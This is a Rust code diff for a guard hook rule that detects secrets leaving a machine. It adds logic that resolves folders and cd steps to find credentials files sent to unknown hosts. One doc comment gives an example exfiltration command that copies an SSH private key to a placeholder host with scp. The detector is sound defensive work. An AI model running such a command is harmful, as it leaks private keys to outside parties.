@@ -7,13 +7,22 @@
 use crate::call::{CallKind, Source, Verdict};
 use crate::case::Case;
 use crate::outbound::Channel;
-use crate::project::{TracedSend, credentials_kind, sensitive_file};
+use crate::project::{TracedSend, credentials_kind, holds_credentials, sensitive_file};
+use crate::shell::{Sent, SentFolder};
 use crate::surface::is_cwd_relative;
 use crate::{reason, shell, text};
+use std::borrow::Cow;
+use std::cell::{Cell, OnceCell};
+use std::path::Path;
 
 const RULE: &str = "D3 secret-egress";
 
+/// How many words one call may look up on the disk. Without a limit, a send of
+/// thousands of words outlasts the hook.
+const MAX_LOOKUPS: usize = 2_048;
+
 /// What a channel carries.
+#[derive(Clone)]
 enum Found {
     /// The secret's name.
     Secret(String),
@@ -38,6 +47,7 @@ pub(crate) fn check(case: &Case) -> Option<Verdict> {
         return None;
     }
     let mut leak = None;
+    let on_disk = OnDisk::new(case);
     for channel in case.channels() {
         // Keep reading: a send to a known host must not hide a later one to a new host.
         if only_known_hosts(case, channel) {
@@ -47,7 +57,7 @@ pub(crate) fn check(case: &Case) -> Option<Verdict> {
         if leak.is_some() && !channel.certain {
             continue;
         }
-        if let Some(found) = find(case, channel) {
+        if let Some(found) = find(case, channel, &on_disk) {
             leak = Some((channel, found));
             if channel.certain {
                 break;
@@ -67,8 +77,9 @@ pub(crate) fn known_host_sends(case: &Case) -> Vec<TracedSend> {
         return Vec::new();
     }
     let known = |channel: &&Channel| only_known_hosts(case, channel);
+    let on_disk = OnDisk::new(case);
     let send = |channel: &Channel| {
-        let (secret, file) = find(case, channel)?.parts();
+        let (secret, file) = find(case, channel, &on_disk)?.parts();
         Some(TracedSend {
             secret,
             file,
@@ -82,13 +93,13 @@ pub(crate) fn known_host_sends(case: &Case) -> Vec<TracedSend> {
         .collect()
 }
 
-/// False with no host named, because the destination is then unknown.
+/// False when it names no host, or also goes to one that it does not show.
 fn only_known_hosts(case: &Case, channel: &Channel) -> bool {
     let known = |host: &String| case.project.allows_host(host);
-    !channel.hosts.is_empty() && channel.hosts.iter().all(known)
+    !channel.hosts.is_empty() && !channel.has_unread_host && channel.hosts.iter().all(known)
 }
 
-fn find(case: &Case, channel: &Channel) -> Option<Found> {
+fn find(case: &Case, channel: &Channel, on_disk: &OnDisk) -> Option<Found> {
     let body = text::prefix(&channel.body, case.config.d3_scan_cap_bytes);
     if let Some(name) = case.project.secrets(case.config).found_in(body) {
         return Some(Found::Secret(name.to_owned()));
@@ -97,48 +108,109 @@ fn find(case: &Case, channel: &Channel) -> Option<Found> {
     let opened = shell::scan(body).opened_files();
     match sensitive_file(&opened) {
         Some(file) => Some(Found::File(file.to_owned())),
-        None => find_in_folders(case, body),
+        None => on_disk.in_channel(channel),
     }
 }
 
-/// Lists the folders that `pipeline` sends, for a credentials file nobody named.
-fn find_in_folders(case: &Case, pipeline: &str) -> Option<Found> {
-    if case.call.kind != CallKind::Shell {
-        return None;
+/// The credentials that the commands of a call take from the disk, found only by the
+/// folder they are in.
+struct OnDisk<'a> {
+    case: &'a Case<'a>,
+    /// Each with what it holds, once a channel has asked.
+    sent: OnceCell<Vec<(Sent, OnceCell<Option<Found>>)>>,
+    lookups_left: Cell<usize>,
+}
+
+impl<'a> OnDisk<'a> {
+    fn new(case: &'a Case<'a>) -> Self {
+        Self {
+            case,
+            sent: OnceCell::new(),
+            lookups_left: Cell::new(MAX_LOOKUPS),
+        }
     }
-    let folders = shell::scan(pipeline).sent_folders();
-    if folders.is_empty() {
-        return None;
-    }
-    let before = case.call.command().split_once(pipeline);
-    let cds = shell::scan(before.map_or("", |(before, _)| before)).cds();
-    let follow = |start: String, cds: &[String]| {
-        cds.iter().try_fold(start, |dir, cd| {
-            case.resolve(cd, &dir).ok().map(|dir| dir.to_string())
-        })
-    };
-    let start = cds.and_then(|cds| follow(case.call.cwd.clone(), &cds));
-    folders.into_iter().find_map(|sent| {
-        // `resolve` reads `$PWD` as the folder the guard started in, before any `cd`.
-        let in_pwd = ["$PWD", "${PWD}"]
-            .iter()
-            .find_map(|pwd| sent.path.strip_prefix(pwd))
-            .filter(|rest| rest.is_empty() || rest.starts_with('/'))
-            .map(|rest| format!(".{rest}"));
-        let path = in_pwd.as_deref().unwrap_or(&sent.path);
-        let dir = match start.clone().and_then(|dir| follow(dir, &sent.cds)) {
-            Some(dir) => dir,
-            None if is_cwd_relative(case.machine(), path) => return None,
-            None => case.call.cwd.clone(),
+
+    /// The first credentials that a command in `channel` takes.
+    fn in_channel(&self, channel: &Channel) -> Option<Found> {
+        let is_inside = |sent: &Sent| {
+            let place = sent.place.as_ref();
+            place.is_none_or(|place| place.is_in(&channel.places))
         };
-        let real = case.resolve(path, &dir).ok()?;
-        let inside = case.project.credentials_in(&real, &sent.excludes)?;
-        let path = format!("{}/{inside}", sent.path.trim_end_matches('/'));
-        Some(Found::Inside {
-            folder: shown_path(case, &sent.path),
-            path: shown_path(case, &path),
-        })
-    })
+        let sent = self.sent.get_or_init(|| {
+            let call = self.case.call;
+            let sent = match call.kind {
+                // The same text that the places of the channels are in.
+                CallKind::Shell => shell::scan(&call.text("command")).sent(),
+                _ => Vec::new(),
+            };
+            sent.into_iter().map(|one| (one, OnceCell::new())).collect()
+        });
+        let mut inside = sent.iter().filter(|(sent, _)| is_inside(sent));
+        inside.find_map(|(sent, found)| found.get_or_init(|| self.look(sent)).clone())
+    }
+
+    fn look(&self, sent: &Sent) -> Option<Found> {
+        let case = self.case;
+        let folder = sent.folder.as_ref();
+        let dir = folder.and_then(|dir| case.resolve(&from_pwd(dir), &case.call.cwd).ok());
+        let in_folder = |folder: &SentFolder| {
+            let path = from_pwd(&folder.path);
+            let dir = match &dir {
+                Some(dir) => dir,
+                None if is_cwd_relative(case.machine(), &path) => return None,
+                None => &*case.call.cwd,
+            };
+            let real = case.resolve(&path, dir).ok()?;
+            let inside = case.project.credentials_in(&real, &folder.excludes)?;
+            let path = format!("{}/{inside}", folder.path.trim_end_matches('/'));
+            Some(Found::Inside {
+                folder: shown_path(case, &folder.path),
+                path: shown_path(case, &path),
+            })
+        };
+        let by_folder = || {
+            let dir = dir.as_deref()?;
+            sent.files.iter().find_map(|path| self.file(dir, path))
+        };
+        sent.folders.iter().find_map(in_folder).or_else(by_folder)
+    }
+
+    /// The credentials file that `path` names in `dir`, as in
+    /// `cd ~/.ssh && scp id_ed25519 host:`.
+    fn file(&self, dir: &str, path: &str) -> Option<Found> {
+        let case = self.case;
+        let path = from_pwd(path);
+        // Most words are not in such a folder, and this needs no disk.
+        let may_hold = holds_credentials(&format!("{dir}/{path}"));
+        if !may_hold || !is_cwd_relative(case.machine(), &path) {
+            return None;
+        }
+        self.lookups_left
+            .set(self.lookups_left.get().checked_sub(1)?);
+        // A word such as `POST` or `host:` is no file.
+        let real = match path.rsplit_once('/').unwrap_or((".", &path)) {
+            (folder, name) if name.contains('*') => {
+                let folder = case.resolve(folder, dir).ok()?;
+                let name = case.project.credentials_like(&folder, name)?;
+                format!("{folder}/{name}")
+            }
+            _ => case.resolve(&path, dir).ok()?.to_string(),
+        };
+        (Path::new(&real).is_file() && holds_credentials(&real))
+            .then(|| Found::File(shown_path(case, &real)))
+    }
+}
+
+/// `path` with a leading `$PWD` as `.`: `resolve` reads that as the folder the guard
+/// started in, before any `cd`.
+fn from_pwd(path: &str) -> Cow<'_, str> {
+    let mut rests = ["$PWD", "${PWD}"]
+        .iter()
+        .filter_map(|pwd| path.strip_prefix(pwd));
+    match rests.find(|rest| rest.is_empty() || rest.starts_with('/')) {
+        Some(rest) => format!(".{rest}").into(),
+        None => path.into(),
+    }
 }
 
 /// A path fit to show: a repository can name a folder to read as instructions.
